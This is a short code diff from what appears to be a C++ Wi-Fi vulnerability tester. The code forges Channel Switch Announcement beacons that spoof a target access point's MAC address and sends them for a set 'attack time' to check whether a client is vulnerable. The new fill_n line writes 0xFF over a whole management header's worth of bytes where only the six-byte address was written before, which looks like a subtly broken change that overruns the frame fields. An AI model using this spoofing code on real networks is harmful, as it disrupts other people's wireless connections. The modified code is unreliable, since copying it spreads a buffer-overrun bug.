@@ -79,7 +79,7 @@ frame_raw_t get_CSA_beacon(const MacAddr &ap_mac, const Channel &ap_channel, con
 	};
 	frame_raw_t raw = ensure_radiotap(src_raw ? *src_raw : make_minimal());
 	const size_t hdr = radiotap::get_rt_len(raw);
-	fill_n(raw.begin() + static_cast<ptrdiff_t>(hdr + offsetof(dot11::MgmtHdr, addr1)), dot11::MAC_ADDRESS_SIZE, uint8_t{0xFF});
+	fill_n(raw.begin() + static_cast<ptrdiff_t>(hdr + offsetof(dot11::MgmtHdr, addr1)), sizeof(dot11::MgmtHdr), uint8_t{0xFF});
 	ranges::copy(ap_mac.bytes, raw.begin() + static_cast<ptrdiff_t>(hdr + offsetof(dot11::MgmtHdr, addr2)));
 	ranges::copy(ap_mac.bytes, raw.begin() + static_cast<ptrdiff_t>(hdr + offsetof(dot11::MgmtHdr, addr3)));
 	// CSA IE: mode=1, new_channel, switch_count
@@ -131,7 +131,7 @@ void check_vulnerable(const MacAddr &ap_mac, const MacAddr &sta_mac, const strin
 	PacketSender sender{ iface_name };
 	const auto end_time = steady_clock::now() + seconds(attack_time);
 	const unique_ptr<Dot11Beacon> beacon =
-		scan::RSN_scan(iface_name, RSN_scan_timeout_sec, tins_mac(ap_mac), nullopt, netns);
+		scan::RSN_scan(iface_name, RSN_scan_timeout_sec, ap_mac, nullopt, netns);
 	if(!beacon) throw run_err("Not found beacon for reproduce");
 	const uint64_t ap_tsf0 = beacon->timestamp();
 	const auto scan_time = steady_clock::now();
